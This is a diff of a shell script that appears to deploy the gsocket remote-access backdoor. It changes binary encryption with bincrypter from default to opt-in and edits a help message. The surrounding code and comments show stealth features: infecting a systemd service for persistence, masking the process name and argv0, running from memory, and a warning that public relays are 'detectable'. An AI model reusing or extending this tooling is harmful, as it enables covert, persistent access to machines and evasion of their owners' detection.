@@ -48,8 +48,8 @@
 #       - Try NO to infect a systemd service before any other persistency
 # GS_NOFFPID=1
 #       - Do not fast forward to a small pid.
-# GS_NOBC=1
-#       - Do not encrypt binary (bincrypter)
+# GS_BC=1
+#       - Encrypt binary with bincrypter
 # GS_NOREEXEC=1
 #       - Do not re-exec or change argv0.
 # GS_NOCCG=1
@@ -237,7 +237,6 @@ CONFIG_DIR_NAME_DEFAULT="${config_dir_name_arr[$((RANDOM % ${#config_dir_name_ar
 # GS_NOTE=1
 GS_FFPID=1
 GS_REEXEC=1
-GS_BC=1
 [ -z "$GS_SYSTEMD_PERSIST" ] && GS_SYSTEMD_PERSIST="oneshot"
 GS_MEMEXEC=1
 #GS_SYSTEMD_PERSIST="default"
@@ -247,7 +246,6 @@ GS_MEMEXEC=1
 [ -n "$GS_NOFFPID" ] && { unset GS_FFPID GS_NOFFPID; }
 [ -n "$GS_NOREEXEC" ] && unset GS_REEXEC
 [ -n "$GS_NOMEMEXEC" ] && unset GS_MEMEXEC
-[ -n "$GS_NOBC" ] && { unset GS_BC GS_NOBC; }
 # If no MEMEXEC then also disable BC (which depends on MEMEXEC)
 [ -z "$GS_MEMEXEC" ] && unset GS_BC # implied
 unset SYSTEMD_INSTALL_CHECK_IS_ACTIVE
@@ -1676,11 +1674,11 @@ do_bincrypter() {
 	local dst="$1"
 	local str
 
-	[ -z "$GS_BC" ] && return
 	str="Bincrypter........................................................................."
 	[ -n "$BC_LOCK" ] && str="Bincrypter (BC_LOCK=${BC_LOCK:0:10}...)........................................................................."
 	echo -en "${str:0:70}"
 
+	[ -z "$GS_BC" ] && { SKIP_OUT "set ${CDC}GS_BC=1${CN} to encrypt binary."; return 0; }
 	declare -F _bincrypter >/dev/null || {
 		SKIP_OUT "bincrypter not available"
 		return 0 # continue
@@ -2507,7 +2505,7 @@ gs_start
     ${CDC}GS_NAME='<processname>'${CN}"
 [ -z "$GS_HOST" ] && WARN "😱 Using public relays is detectable.
     Run your own relay: ${CB}${CUL}https://github.com/hackerschoice/gsocket-relay/blob/main/README2.md${CN}
-    Set ${CB}GS_HOST='<hostname>'${CN}"
+    and set ${CDC}GS_HOST='<IP/hostname>'${CN}"
 
 [[ "$GS_URL_DEPLOY" == "https://gsocket.io"* ]] && {
 	unset str
